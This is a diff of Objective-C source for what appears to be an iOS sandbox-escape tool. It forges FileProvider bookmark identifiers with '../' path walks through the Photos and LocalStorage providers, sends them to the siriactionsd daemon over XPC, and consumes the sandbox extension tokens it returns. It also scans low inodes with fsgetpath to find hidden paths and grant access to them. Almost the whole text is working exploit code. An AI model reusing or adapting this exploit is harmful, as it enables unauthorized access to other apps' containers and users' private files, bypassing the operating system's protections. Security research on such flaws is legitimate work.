-    gSweep = completed;
-    [lock unlock];
-
-    return @{ @"tried": @(tried), @"resolved": @(resolved), @"hidden": @(hidden),
-              @"elapsed": @(el), @"categories": catsOut, @"paths": completed };
-}
-
-
-
-// A real FileProvider bookmark supplies the opaque prefix siriactionsd expects.
-// The vulnerable resolve path does not recheck it against the replacement
-// provider/domain/item, so a LocalStorage ("On My iPhone") bookmark works as
-// well as a CloudDocs one. Reference: WQFiles wq_hd_carrier().
-static NSString *const kHotd0gCarrierPref = @"Hotd0gCarrierBookmark.v1";
-static NSData *gHotd0gCarrierBM = nil;
-static NSString *gHotd0gCarrierBlob = nil;
-static CFAbsoluteTime gHotd0gCarrierLastAttempt = 0;
-static NSLock *gHotd0gCarrierLock = nil;
-static const NSTimeInterval kHotd0gCarrierRetry = 60.0;
-
-static NSLock *CarrierLock(void) {
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ gHotd0gCarrierLock = [NSLock new]; });
-    return gHotd0gCarrierLock;
-}
-
-static BOOL CarrierFromBookmark(NSData *bm, NSData **outBM, NSString **outBlob) {
-    if (!bm.length) return NO;
-    NSData *rec = BMRecordFor(bm, 0x2070, NULL);
-    NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
-    if (![fpid isKindOfClass:NSString.class] || ![fpid hasPrefix:@"fp:/"]) return NO;
-    NSString *blob = nil;
-    // The blob is base64 and may itself contain "/", so split at "/com.".
-    NSRange provider = [fpid rangeOfString:@"/com." options:0
-                                     range:NSMakeRange(4, fpid.length - 4)];
-    if (provider.location != NSNotFound && provider.location > 4) {
-        blob = [fpid substringWithRange:NSMakeRange(4, provider.location - 4)];
-    } else {
-        NSArray<NSString *> *parts = [fpid componentsSeparatedByString:@"/"];
-        if (parts.count >= 4 && parts[1].length) blob = parts[1];
-    }
-    if (!blob.length) return NO;
-    if (outBM) *outBM = bm;
-    if (outBlob) *outBlob = blob;
-    return YES;
-}
-
-static void InstallCarrier(NSData *bm, NSString *blob) {
-    if (!bm.length || !blob.length) return;
-    NSLock *lock = CarrierLock();
-    [lock lock];
-    gHotd0gCarrierBM = bm;
-    gHotd0gCarrierBlob = blob;
-    [lock unlock];
-    [NSUserDefaults.standardUserDefaults setObject:bm forKey:kHotd0gCarrierPref];
-    L(@"carrier bookmark installed (%lu bytes)", (unsigned long)bm.length);
-}
-
-static BOOL TryCarrierPath(NSString *path, BOOL requireStat, NSString *label) {
-    if (!path.length) return NO;
-    if (requireStat) {
-        struct stat st;
-        if (lstat(path.fileSystemRepresentation, &st) != 0) return NO;
-    }
-    NSString *e = nil;
-    NSData *bm = BookmarkFor(path, &e);
-    NSData *found = nil; NSString *blob = nil;
-    if (!CarrierFromBookmark(bm, &found, &blob)) return NO;
-    InstallCarrier(found, blob);
-    L(@"carrier from %@", label ?: path.lastPathComponent ?: @"item");
-    return YES;
-}
-
-static BOOL ScanCarrierDirectory(NSString *dir, NSUInteger depth, NSString *label) {
-    if (!dir.length) return NO;
-    if (TryCarrierPath(dir, NO, label)) return YES;
-    if (depth == 0) return NO;
-    NSArray<NSString *> *entries = [NSFileManager.defaultManager contentsOfDirectoryAtPath:dir error:NULL];
-    if (!entries.count) return NO;
-    NSUInteger checked = 0;
-    for (NSString *entry in [entries sortedArrayUsingSelector:@selector(compare:)]) {
-        if ([entry hasPrefix:@"."]) continue;
-        NSString *child = [dir stringByAppendingPathComponent:entry];
-        if (TryCarrierPath(child, NO, label)) return YES;
-        if (depth > 1 && ScanCarrierDirectory(child, depth - 1, label)) return YES;
-        if (++checked >= 16) break;
-    }
-    return NO;
-}
-
-static BOOL FindAutomaticCarrier(void) {
-    // 1. Our own Documents folder. With UIFileSharingEnabled it appears in
-    // Files under "On My iPhone" and its bookmark carries a LocalStorage
-    // FileProvider identifier, so no iCloud setup is required.
-    NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-    if (ownDocs.length) {
-        // A visible file is indexed by the on-device LocalStorage FileProvider
-        // even on iOS 27.3+, while a hidden dotfile may fail to resolve.
-        NSString *carrierFile = [ownDocs stringByAppendingPathComponent:@"SwissKnife.carrier"];
-        if (![NSFileManager.defaultManager fileExistsAtPath:carrierFile]) {
-            [[@"swissknife" dataUsingEncoding:NSUTF8StringEncoding] writeToFile:carrierFile atomically:YES];
-        }
-        if (TryCarrierPath(carrierFile, YES, @"own Documents carrier file")) return YES;
-    }
-    if (TryCarrierPath(ownDocs, YES, @"own Documents")) return YES;
-
-    // 2. A previous carrier saved in UserDefaults.
-    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kHotd0gCarrierPref];
-    if (saved.length) {
-        NSData *found = nil; NSString *blob = nil;
-        if (CarrierFromBookmark(saved, &found, &blob)) {
-            InstallCarrier(found, blob);
-            L(@"carrier from saved bookmark");
-            return YES;
-        }
-        [NSUserDefaults.standardUserDefaults removeObjectForKey:kHotd0gCarrierPref];
-    }
-
-    // 3. Mobile Documents and iCloud Drive.
-    NSString *docs = @"/private/var/mobile/Library/Mobile Documents";
-    NSString *cloud = [docs stringByAppendingPathComponent:@"com~apple~CloudDocs"];
-    NSString *docsErr = nil;
-    NSData *docsBM = BookmarkFor(docs, &docsErr);
-    if (CarrierFromBookmark(docsBM, NULL, NULL)) {
-        NSData *found = nil; NSString *blob = nil;
-        if (CarrierFromBookmark(docsBM, &found, &blob)) {
-            InstallCarrier(found, blob);
-            L(@"carrier from Mobile Documents");
-            return YES;
-        }
-    }
-    // Bootstrap: resolving Mobile Documents grants temporary access, which
-    // lets us bookmark CloudDocs and other providers even when listing is
-    // sandbox-denied before the first grant.
-    if (gProxy && docsBM.length) {
-        NSString *url = nil, *err = nil; NSData *scope = nil;
-        if (ResolveOnceTimeoutOnProxy(gProxy, BMWithoutExtensions(docsBM), &url, &scope, &err, 4.0)) {
-            if (scope.length) {
-                int64_t bootstrapHandle = ConsumeScope(scope);
-                if (bootstrapHandle >= 0) L(@"Mobile Documents bootstrap granted");
-            }
-        } else {
-            L(@"Mobile Documents bootstrap failed (%@)", err ?: @"no token");
-        }
-    }
-    if (TryCarrierPath(cloud, NO, @"iCloud Drive")) return YES;
-    NSArray<NSString *> *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:docs error:NULL];
-    for (NSString *child in [children sortedArrayUsingSelector:@selector(compare:)]) {
-        if ([child hasPrefix:@"."] || [child isEqualToString:@"com~apple~CloudDocs"]) continue;
-        if (TryCarrierPath([docs stringByAppendingPathComponent:child], NO, @"Mobile Documents child")) return YES;
-    }
-    if (ScanCarrierDirectory(docs, 2, @"Mobile Documents child")) return YES;
-
-    // 4. "File Provider Storage" directories of shared App Groups.
-    NSString *groupRoot = @"/private/var/mobile/Containers/Shared/AppGroup";
-    NSArray<NSString *> *groups = [NSFileManager.defaultManager contentsOfDirectoryAtPath:groupRoot error:NULL];
-    for (NSString *group in groups) {
-        NSString *storage = [[groupRoot stringByAppendingPathComponent:group]
-                             stringByAppendingPathComponent:@"File Provider Storage"];
-        if (ScanCarrierDirectory(storage, 2, @"File Provider Storage")) return YES;
-    }
-    return NO;
-}
-
-static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain) {
-    NSLock *lock = CarrierLock();
-    [lock lock];
-    NSData *cachedBM = gHotd0gCarrierBM;
-    NSString *cachedBlob = gHotd0gCarrierBlob;
-    [lock unlock];
-    if (!cachedBM.length || !cachedBlob.length) {
-        CFAbsoluteTime now = CFAbsoluteTimeGetCurrent();
-        [lock lock];
-        BOOL throttled = gHotd0gCarrierLastAttempt > 0 &&
-                         now - gHotd0gCarrierLastAttempt < kHotd0gCarrierRetry;
-        if (!throttled) gHotd0gCarrierLastAttempt = now;
-        [lock unlock];
-        if (!throttled) FindAutomaticCarrier();
-        [lock lock];
-        cachedBM = gHotd0gCarrierBM;
-        cachedBlob = gHotd0gCarrierBlob;
-        [lock unlock];
-    }
-    if (!cachedBM.length || !cachedBlob.length) {
-        L(@"no FileProvider carrier found");
+static BOOL ResolveOnceTimeoutOnProxy(id proxy, NSData *bookmark,
+                                      NSString **outURL, NSData **outScope,
+                                      NSString **outError, NSTimeInterval timeout) {
+    if (!proxy) {
+        if (outError) *outError = @"no XPC proxy";
         return NO;
     }
-    if (outBM) *outBM = cachedBM;
-    if (outBlob) *outBlob = cachedBlob;
-    if (outDomain) *outDomain = @"";
+    __block NSString *url = nil;
+    __block NSString *error = nil;
+    __block NSData *scope = nil;
+    dispatch_semaphore_t semaphore = dispatch_semaphore_create(0);
+    SetLastXPCError(nil);
+    BeginPending(semaphore);
+    [(id<HDVoiceShortcuts>)proxy resolveBookmarkData:bookmark
+                                         completion:^(FPSandboxingURLWrapper *wrapper,
+                                                      NSData *replyBookmark, NSError *replyError) {
+        id object = (id)wrapper;
+        if (object) {
+            @try {
+                scope = [object valueForKey:@"scope"];
+                url = [[object valueForKey:@"url"] path];
+            } @catch (NSException *exception) {
+                error = exception.reason;
+            }
+        }
+        if (replyError) {
+            error = [NSString stringWithFormat:@"%@ %ld %@", replyError.domain,
+                     (long)replyError.code, replyError.localizedDescription ?: @""];
+        }
+        dispatch_semaphore_signal(semaphore);
+    }];
+    BOOL timedOut = dispatch_semaphore_wait(semaphore,
+        dispatch_time(DISPATCH_TIME_NOW, (int64_t)(timeout * NSEC_PER_SEC))) != 0;
+    EndPending();
+    if (timedOut) {
+        if (outError) *outError = [NSString stringWithFormat:@"no reply within %.1f seconds", timeout];
+        return NO;
+    }
+    NSString *proxyError = LastXPCError();
+    if (!scope.length && !error.length && proxyError.length) {
+        error = proxyError;
+    }
+    if (outURL) *outURL = url;
+    if (outScope) *outScope = scope;
+    if (outError) *outError = error;
+    return scope.length > 0;
+}
+
+static BOOL ResolveOnceTimeout(NSData *bookmark, NSString **outURL, NSData **outScope,
+                               NSString **outError, NSTimeInterval timeout) {
+    return ResolveOnceTimeoutOnProxy(gProxy, bookmark, outURL, outScope, outError, timeout);
+}
+
+static int64_t ConsumeScope(NSData *scope) {
+    if (!scope.length) return -1;
+    NSMutableData *token = [scope mutableCopy];
+    char nul = 0;
+    [token appendBytes:&nul length:1];
+    return sandbox_extension_consume((const char *)token.bytes);
+}
+
+/// Public: consume a sandbox-extension token string copied from the blobswap
+/// hotd0g helper. Returns the extension handle (>= 0) or a negative value.
+int64_t hd_consume_token(NSString *token) {
+    if (!token.length) return -1;
+    const char *utf8 = token.UTF8String;
+    if (!utf8 || utf8[0] == '\0') return -1;
+    int64_t handle = sandbox_extension_consume(utf8);
+    if (handle >= 0) {
+        L(@"consume_token: ok (handle %lld)", handle);
+    } else {
+        L(@"consume_token: failed (errno=%d)", errno);
+    }
+    return handle;
+}
+
+#pragma mark - blobswap grant
+
+/// Translates an absolute target into the relative item the Photos file
+/// provider resolves. blobswap uses the same `../` walks for Media and
+/// Containers; Library is one level further out, next to Media.
+static NSString *BSRelativePath(NSString *target) {
+    NSString *media = @"/private/var/mobile/Media";
+    NSString *containers = @"/private/var/mobile/Containers";
+    NSString *library = @"/private/var/mobile/Library";
+
+    if ([target isEqualToString:media] ||
+        [target hasPrefix:[media stringByAppendingString:@"/"]]) {
+        NSString *tail = target.length > media.length
+            ? [target substringFromIndex:media.length] : @"";
+        return [@"../../../../../Media" stringByAppendingString:tail];
+    }
+    if ([target hasPrefix:[containers stringByAppendingString:@"/"]]) {
+        return [@"../../../../"
+            stringByAppendingString:[target substringFromIndex:containers.length + 1]];
+    }
+    if ([target isEqualToString:library] ||
+        [target hasPrefix:[library stringByAppendingString:@"/"]]) {
+        NSString *tail = target.length > library.length
+            ? [target substringFromIndex:library.length] : @"";
+        return [@"../../../../../Library" stringByAppendingString:tail];
+    }
+    return nil;
+}
+
+/// Reads the FileProvider identifier (blob) out of the carrier bookmark's
+/// 0x2070 record, i.e. the second component of its `fp:/<blob>/...` string.
+static NSString *BSCarrierBlob(NSData *bookmark, NSString **outError) {
+    BOOL ok = YES;
+    uint32_t header = BMRead32(bookmark, 12, &ok);
+    uint32_t offset = BMKeyOffset(bookmark, header, 0x2070);
+    if (!ok || offset == UINT32_MAX) {
+        if (outError) *outError = @"the carrier has no FileProvider identifier";
+        return nil;
+    }
+
+    NSUInteger base = header + offset;
+    uint32_t length = BMRead32(bookmark, base, &ok);
+    if (!ok || base + 8 + length > bookmark.length) {
+        if (outError) *outError = @"the carrier's identifier record is invalid";
+        return nil;
+    }
+
+    NSString *identifier = [[NSString alloc]
+        initWithBytes:(const uint8_t *)bookmark.bytes + base + 8
+               length:length
+             encoding:NSUTF8StringEncoding];
+    NSArray<NSString *> *parts = [identifier componentsSeparatedByString:@"/"];
+    if (parts.count < 4 || !parts[1].length) {
+        if (outError) *outError = @"unexpected carrier identifier";
+        return nil;
+    }
+    return parts[1];
+}
+
+/// Public diagnostics for the carrier setup screen: is one set, and does it
+/// actually carry a FileProvider identifier we can forge?
+NSDictionary *hd_carrier_status(void) {
+    NSMutableDictionary *info = [NSMutableDictionary dictionary];
+    info[@"set"] = @(gCarrier.length > 0);
+    info[@"length"] = @(gCarrier.length);
+    if (!gCarrier.length) return info;
+
+    BOOL ok = YES;
+    uint32_t header = BMRead32(gCarrier, 12, &ok);
+    uint32_t offset = BMKeyOffset(gCarrier, header, 0x2070);
+    BOOL hasFpid = ok && offset != UINT32_MAX;
+    info[@"hasFpid"] = @(hasFpid);
+    if (hasFpid) {
+        NSData *record = BMRecordFor(gCarrier, 0x2070, NULL);
+        NSString *fpid = record
+            ? [[NSString alloc] initWithData:record encoding:NSUTF8StringEncoding] : nil;
+        info[@"fpid"] = fpid.length ? fpid : @"";
+    }
+    return info;
+}
+
+/// Forges the carrier's fpid to the Photos file provider and consumes the scope
+/// the daemon returns. Same shape as blobswap's `bs_grant`.
+static NSDictionary *hd_blobswap_grant(NSString *target) {
+    if (!gCarrier.length) {
+        return @{ @"ok": @NO, @"stage": @"carrier",
+                  @"detail": @"no carrier bookmark has been selected" };
+    }
+
+    NSString *relative = BSRelativePath(target);
+    if (!relative.length) {
+        return @{ @"ok": @NO, @"stage": @"path",
+                  @"detail": @"the target is outside Media, Containers, and Library" };
+    }
+
+    NSString *carrierError = nil;
+    NSString *blob = BSCarrierBlob(gCarrier, &carrierError);
+    if (!blob.length) {
+        return @{ @"ok": @NO, @"stage": @"carrier",
+                  @"detail": carrierError ?: @"the carrier is unusable" };
+    }
+
+    NSString *fpid = [NSString stringWithFormat:
+        @"fp:/%@/com.apple.mobileslideshow.PhotosFileProvider//%@", blob, relative];
+
+    uint8_t *forgedBytes = NULL;
+    size_t forgedLength = 0;
+    if (!bm_replace_fpid((const uint8_t *)gCarrier.bytes, gCarrier.length,
+                         fpid.UTF8String, &forgedBytes, &forgedLength)) {
+        return @{ @"ok": @NO, @"stage": @"forge",
+                  @"detail": @"could not forge the carrier bookmark" };
+    }
+    NSData *forged = [NSData dataWithBytes:forgedBytes length:forgedLength];
+    free(forgedBytes);
+
+    NSString *url = nil;
+    NSString *error = nil;
+    NSData *scope = nil;
+    if (!ResolveOnceTimeout(forged, &url, &scope, &error, 8)) {
+        if (ConnectionLost()) {
+            return @{ @"ok": @NO, @"stage": @"interrupted",
+                      @"detail": @"the XPC connection was interrupted" };
+        }
+        return @{ @"ok": @NO, @"stage": @"resolve",
+                  @"detail": error.length ? error : @"no scope token in the reply" };
+    }
+
+    int64_t handle = ConsumeScope(scope);
+    if (handle < 0) {
+        return @{ @"ok": @NO, @"stage": @"consume",
+                  @"detail": @"the sandbox extension could not be consumed" };
+    }
+
+    NSString *resolved = NormalizedPrivatePath(url);
+    L(@"grant(blobswap): %@ -> %@ (handle %lld, token %@)", target,
+      resolved.length ? resolved : @"?", handle, TokenClass(scope));
+    return @{ @"ok": @YES, @"stage": @"done",
+              @"path": resolved.length ? resolved : target,
+              @"handle": @(handle),
+              @"tokenClass": TokenClass(scope) };
+}
+
+NSDictionary<NSString *, id> *hd_photos_grant(NSString *path) {
+    NSDictionary<NSString *, id> *result = hd_blobswap_grant(path);
+    if ([result[@"ok"] boolValue]) return result;
+    return @{ @"ok": @NO, @"error": result[@"detail"] ?: @"grant failed" };
+}
+
+static NSData *BookmarkFor(NSString *path, NSString **outError) {
+    NSError *error = nil;
+    NSData *bookmark = [[NSURL fileURLWithPath:path]
+        bookmarkDataWithOptions:0
+        includingResourceValuesForKeys:nil
+        relativeToURL:nil
+        error:&error];
+    if (!bookmark.length && outError) {
+        *outError = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+    }
+    return bookmark;
+}
+
+#pragma mark - granting
+
+static NSDictionary *hd_bookmark_grant(NSString *path);
+
+/// Legacy carrier: an iCloud Drive bookmark. Kept only as a convenience for
+/// devices where iCloud Drive exists; the user-selected On My iPhone carrier in
+/// `gCarrier` always wins because many devices have no iCloud Drive at all.
+static NSData *LegacyFPCarrier(NSString **outError) {
+    static NSData *carrier = nil;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        NSString *cloudDocs = @"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs";
+        NSString *error = nil;
+        NSData *bookmark = BookmarkFor(cloudDocs, &error);
+        if (!bookmark.length) {
+            // Some builds hide the iCloud path until the process holds an
+            // extension for the parent folder.
+            L(@"carrier: iCloud bookmark failed (%@), granting the parent first", error ?: @"unknown");
+            hd_bookmark_grant(@"/private/var/mobile/Library/Mobile Documents");
+            bookmark = BookmarkFor(cloudDocs, &error);
+        }
+        if (bookmark.length) {
+            carrier = bookmark;
+            L(@"carrier: using the legacy iCloud bookmark (%lu bytes)",
+              (unsigned long)bookmark.length);
+        } else {
+            L(@"carrier: no iCloud bookmark (%@)", error ?: @"unknown");
+        }
+    });
+    if (!carrier && outError) *outError = @"no iCloud carrier is available";
+    return carrier;
+}
+
+/// A carrier bookmark plus the identifier components we must reuse: the blob is
+/// required; the domain is used by the plain LocalStorage route.
+static BOOL FPCarrier(NSData **outBookmark, NSString **outBlob, NSString **outDomain,
+                      NSString **outError) {
+    NSString *legacyError = nil;
+    NSData *bookmark = gCarrier.length ? gCarrier : LegacyFPCarrier(&legacyError);
+    if (!bookmark.length) {
+        if (outError) *outError = legacyError ?: @"no carrier bookmark is available";
+        return NO;
+    }
+
+    NSData *record = BMRecordFor(bookmark, 0x2070, NULL);
+    NSString *fpid = record ? [[NSString alloc] initWithData:record encoding:NSUTF8StringEncoding] : nil;
+    NSArray *parts = [fpid componentsSeparatedByString:@"/"];
+    if (parts.count < 4) {
+        if (outError) {
+            *outError = gCarrier.length
+                ? @"the selected folder has no FileProvider identifier; pick a folder under On My iPhone"
+                : @"the iCloud carrier has no FileProvider identifier";
+        }
+        return NO;
+    }
+
+    if (outBookmark) *outBookmark = bookmark;
+    if (outBlob) *outBlob = parts[1];
+    if (outDomain) *outDomain = parts[3];
     return YES;
 }
 
-
-static NSDictionary *ProbeProviderDomainTimeout(NSString *prov, NSString *domOverride,
-                                                NSString *item, NSTimeInterval timeout) {
-    NSData *bm; NSString *blob, *dom;
-    if (!FPCarrier(&bm, &blob, &dom))
-        return @{ @"provider": prov, @"state": @"error", @"error": @"no carrier bookmark" };
-
-
-
-    if (domOverride != nil) dom = domOverride;
-    NSString *fpid = [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, prov, dom, item];
-    NSString *er = nil;
-    NSData *forged = RebuildWithKey(bm, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding],
-                                    0x0101, NO, &er);
-    if (!forged)
-        return @{ @"provider": prov, @"state": @"error", @"error": er ?: @"rebuild failed" };
-    forged = BMWithoutExtensions(forged);
-    NSString *u = nil, *err = nil; NSData *sc = nil;
-    if (!ResolveOnceTimeout(forged, &u, &sc, &err, timeout)) {
-
-
-        BOOL registered = [err containsString:@"-1005"];
-        BOOL absent = [err containsString:@"-2001"] || [err containsString:@"-2014"];
-        NSString *state = registered ? @"registered" : absent ? @"absent" : @"error";
-        return @{ @"provider": prov, @"state": state, @"error": err ?: @"?" };
+static NSDictionary *ProbeProviderDomain(NSString *provider, NSString *domainOverride,
+                                         NSString *item, NSTimeInterval timeout) {
+    NSData *carrier = nil;
+    NSString *blob = nil;
+    NSString *domain = nil;
+    NSString *carrierError = nil;
+    if (!FPCarrier(&carrier, &blob, &domain, &carrierError)) {
+        return @{ @"ok": @NO, @"stage": @"carrier",
+                  @"detail": carrierError ?: @"could not build the carrier bookmark" };
     }
-    ConsumeScope(sc);
-    NSString *real = NormalizedPrivatePath(u);
-    long entries = -1;
-    DIR *d = opendir(real.fileSystemRepresentation);
-    if (d) {
-        entries = 0;
-        struct dirent *e;
-        while ((e = readdir(d))) {
-            if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
-            entries++;
+    if (domainOverride != nil) domain = domainOverride;
+
+    NSString *fpid = FPIDMake(blob, provider, domain, item);
+    NSString *forgeError = nil;
+    NSData *forged = RebuildWithKey(carrier, 0x2070,
+                                    [fpid dataUsingEncoding:NSUTF8StringEncoding],
+                                    0x0101, NO, &forgeError);
+    if (!forged) {
+        return @{ @"ok": @NO, @"stage": @"forge",
+                  @"detail": forgeError ?: @"could not forge the bookmark" };
+    }
+
+    NSString *url = nil;
+    NSString *error = nil;
+    NSData *scope = nil;
+    if (!ResolveOnceTimeout(forged, &url, &scope, &error, timeout)) {
+        if (ConnectionLost()) {
+            return @{ @"ok": @NO, @"stage": @"interrupted",
+                      @"detail": @"the XPC connection was interrupted" };
         }
-        closedir(d);
+        NSString *detail = error.length ? error : @"no scope token in the reply";
+        return @{ @"ok": @NO, @"stage": @"resolve", @"detail": detail };
     }
-    return @{ @"provider": prov, @"state": @"granted", @"path": real, @"url": u ?: @"",
-              @"tokenClass": TokenClass(sc), @"tokenBytes": @(sc.length),
-              @"writable": @(access(real.fileSystemRepresentation, W_OK) == 0),
-              @"entries": @(entries), @"item": item };
-}
 
-static NSDictionary *ProbeProviderDomain(NSString *prov, NSString *domOverride, NSString *item) {
-    return ProbeProviderDomainTimeout(prov, domOverride, item, 8);
-}
-
-#pragma mark - granting by inode, and the whole-volume browser
-
-
-
-static NSDictionary<NSString *, NSNumber *> *gInoOf = nil;
-
-static NSDictionary<NSString *, NSNumber *> *InoMapFromPaths(NSArray<NSDictionary *> *paths) {
-    NSMutableDictionary *m = [NSMutableDictionary dictionary];
-    for (NSDictionary *en in paths) {
-        NSString *p = en[@"path"];
-        if (!p) continue;
-        m[p] = en[@"ino"];
-        if ([p hasPrefix:@"/private"]) m[[p substringFromIndex:8]] = en[@"ino"];
-        else m[[@"/private" stringByAppendingString:p]] = en[@"ino"];
+    int64_t handle = ConsumeScope(scope);
+    if (handle < 0) {
+        return @{ @"ok": @NO, @"stage": @"consume",
+                  @"detail": @"the sandbox extension could not be consumed" };
     }
-    return [m copy];
+    NSString *resolved = NormalizedPrivatePath(url);
+    L(@"grant(%@ %@): %@ (handle %lld, token %@)",
+      provider, item, resolved.length ? resolved : @"?", handle, TokenClass(scope));
+    return @{ @"ok": @YES, @"stage": @"done",
+              @"path": resolved.length ? resolved : @"",
+              @"handle": @(handle),
+              @"tokenClass": TokenClass(scope) };
 }
 
-// Use an existing sweep snapshot if one happened to run, but never trigger the
-// multi-second whole-volume sweep here: lstat and the anchored directory walk
-// below resolve our paths much faster. Reference: WQFiles wq_hd_inode().
-static NSDictionary<NSString *, NSNumber *> *CachedInoMap(void) {
-    if (gInoOf) return gInoOf;
-    NSArray<NSDictionary *> *paths = SweepSnapshot();
-    if (!paths.count) return @{};
-    gInoOf = InoMapFromPaths(paths);
-    L(@"inode map: %lu paths", (unsigned long)gInoOf.count);
-    return gInoOf ?: @{};
-}
-
-static unsigned long long ResolveInodeByWalk(NSString *path);
-
-NSDictionary *hd_fid_grant(NSString *path) {
-    if (!gProxy) hd_connect();
-    NSNumber *ino = nil;
-    struct stat st;
-    if (lstat(path.fileSystemRepresentation, &st) == 0 && st.st_ino) ino = @(st.st_ino);
-    if (!ino) {
-        NSDictionary<NSString *, NSNumber *> *map = CachedInoMap();
-        NSNumber *known = map[path];
-        if (known) ino = known;
-    }
-    if (!ino) {
-        unsigned long long walked = ResolveInodeByWalk(path);
-        if (walked) ino = @(walked);
-    }
-    if (!ino)
-        return @{ @"ok": @NO, @"path": path, @"stage": @"no-inode",
-                  @"detail": @"inode is unknown for this path" };
-    NSDictionary *r = ProbeProviderDomain(@"com.apple.FileProvider.LocalStorage", @"",
-                                          [NSString stringWithFormat:@"fid=%@", ino]);
-    BOOL ok = [r[@"state"] isEqualToString:@"granted"];
-    return @{ @"ok": @(ok), @"path": path, @"ino": ino,
-              @"resolved": r[@"path"] ?: @"", @"tokenClass": r[@"tokenClass"] ?: @"none",
-              @"tokenBytes": r[@"tokenBytes"] ?: @0, @"writable": r[@"writable"] ?: @NO,
-              @"entries": r[@"entries"] ?: @(-1),
-              @"stage": ok ? @"done" : @"refused", @"detail": r[@"error"] ?: @"" };
-}
-
-
-
-static NSDictionary *GrantFid(unsigned long long ino) {
+/// Grant one inode through the LocalStorage `fid=` namespace.
+static NSDictionary *GrantFid(unsigned long long inode) {
     return ProbeProviderDomain(@"com.apple.FileProvider.LocalStorage", @"",
-                               [NSString stringWithFormat:@"fid=%llu", ino]);
+                               [NSString stringWithFormat:@"fid=%llu", inode], 8);
 }
 
+static NSString *PathForInode(unsigned long long inode, fsid_t fsid) {
+    char buffer[PATH_MAX];
+#pragma clang diagnostic push
+#pragma clang diagnostic ignored "-Wdeprecated-declarations"
+    // SYS_fsgetpath has no supported replacement in the iOS SDK; the public
+    // fsgetpath() wrapper is unavailable here, so the raw syscall stays.
+    long length = syscall(SYS_fsgetpath, buffer, sizeof(buffer), &fsid, inode);
+#pragma clang diagnostic pop
+    if (length <= 0 || length >= (long)sizeof(buffer)) return nil;
+    buffer[length] = 0;
+    return [NSString stringWithUTF8String:buffer];
+}
+
+/// fsgetpath names paths the sandbox hides, so a bounded scan of the data
+/// volume's low inodes reveals the target directory and its ancestors without
+/// needing access first. The scan is cached because it costs one syscall per
+/// inode; the boot probe in `ResolveInodeByWalk` covers inodes above the bound.
+static NSDictionary<NSString *, NSNumber *> *BuildInoMap(void) {
+    static NSDictionary *map = nil;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        NSMutableDictionary *built = [NSMutableDictionary dictionary];
+        struct statfs filesystem;
+        if (statfs("/private/var/mobile", &filesystem) == 0) {
+            fsid_t fsid = filesystem.f_fsid;
+            for (unsigned long long inode = 1; inode <= 65536; inode++) {
+                NSString *path = PathForInode(inode, fsid);
+                if (!path) continue;
+                built[NormalizedPrivatePath(path)] = @(inode);
+            }
+        }
+        map = [built copy];
+        L(@"inode map: %lu paths", (unsigned long)map.count);
+    });
+    return map;
+}
+
+/// Walks from a scanned (or bootstrapped) ancestor down to the leaf, using a
+/// LocalStorage grant for each directory so its entries can be read.
 static unsigned long long ResolveInodeByWalk(NSString *path) {
-    NSDictionary<NSString *, NSNumber *> *map = CachedInoMap();
+    NSDictionary<NSString *, NSNumber *> *map = BuildInoMap();
     NSNumber *known = map[path];
     if (known) return known.unsignedLongLongValue;
 
-    NSArray<NSString *> *comps = path.pathComponents;
-    NSString *anchor = nil; unsigned long long anchorIno = 0; NSUInteger anchorIdx = 0;
+    NSArray<NSString *> *components = path.pathComponents;
+    NSString *anchor = nil;
+    unsigned long long anchorInode = 0;
+    NSUInteger anchorIndex = 0;
 
-    for (NSInteger i = (NSInteger)comps.count - 1; i >= 1; i--) {
-        NSString *a = [NSString pathWithComponents:
-                       [comps subarrayWithRange:NSMakeRange(0, (NSUInteger)i)]];
-        NSNumber *n = map[a];
-        if (!n) {
-            struct stat ast;
-            if (lstat(a.fileSystemRepresentation, &ast) == 0 && ast.st_ino) n = @(ast.st_ino);
+    // Deepest ancestor the scan already named.
+    for (NSInteger i = (NSInteger)components.count - 1; i >= 1; i--) {
+        NSString *candidate = [NSString pathWithComponents:
+                               [components subarrayWithRange:NSMakeRange(0, (NSUInteger)i)]];
+        NSNumber *number = map[candidate];
+        if (number) {
+            anchor = candidate;
+            anchorInode = number.unsignedLongLongValue;
+            anchorIndex = (NSUInteger)i;
+            break;
         }
-        if (n) { anchor = a; anchorIno = n.unsignedLongLongValue; anchorIdx = (NSUInteger)i; break; }
     }
 
-    CFAbsoluteTime deadline = CFAbsoluteTimeGetCurrent() + 8.0;
+    // Bootstrap from the data-volume home if the scan named no ancestor: grant
+    // each low inode and keep the one the daemon resolves to the home path.
     if (!anchor) {
         for (NSString *boot in @[@"/private/var/mobile", @"/private/var"]) {
             if (![path hasPrefix:boot]) continue;
-            for (unsigned long long i = 1; i <= 512; i++) {
-                if (CFAbsoluteTimeGetCurrent() > deadline) break;
-                NSDictionary *r = GrantFid(i);
-                if ([r[@"state"] isEqualToString:@"granted"] && [r[@"path"] isEqualToString:boot]) {
-                    anchor = boot; anchorIno = i; anchorIdx = boot.pathComponents.count; break;
+            for (unsigned long long inode = 1; inode <= 512; inode++) {
+                NSDictionary *grant = GrantFid(inode);
+                if ([grant[@"ok"] boolValue] && [grant[@"path"] isEqualToString:boot]) {
+                    anchor = boot;
+                    anchorInode = inode;
+                    anchorIndex = boot.pathComponents.count;
+                    break;
                 }
             }
             if (anchor) break;
@@ -1391,285 +1051,361 @@ static unsigned long long ResolveInodeByWalk(NSString *path) {
     }
     if (!anchor) return 0;
 
-    unsigned long long curIno = anchorIno;
-    NSString *curPath = anchor;
-    for (NSUInteger i = anchorIdx; i < comps.count; i++) {
-        if (CFAbsoluteTimeGetCurrent() > deadline) return 0;
-        NSString *want = comps[i];
-        if (![GrantFid(curIno)[@"state"] isEqualToString:@"granted"]) return 0;
-        DIR *d = opendir(curPath.fileSystemRepresentation);
-        if (!d) return 0;
